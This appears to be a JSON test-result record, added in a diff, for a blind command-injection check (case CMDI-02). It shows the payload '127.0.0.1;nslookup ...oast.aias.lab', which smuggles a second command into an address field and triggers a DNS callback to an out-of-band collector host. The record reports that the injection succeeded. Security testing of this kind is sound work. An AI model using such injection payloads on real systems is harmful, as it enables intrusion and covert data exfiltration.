@@ -1,0 +1,15 @@
+{
+  "case": "CMDI-02",
+  "ok": true,
+  "expect": "blind_oast_sink_received",
+  "got": "hit=True sink_before=0 sink_after=2",
+  "extra": {
+    "marker": "aiase3536e7d0745",
+    "payload": "127.0.0.1;nslookup aiase3536e7d0745.oast.aias.lab",
+    "new_sink_entries": [
+      "127.0.0.1",
+      "aiase3536e7d0745.oast.aias.lab"
+    ],
+    "sink_size": 2
+  }
+}
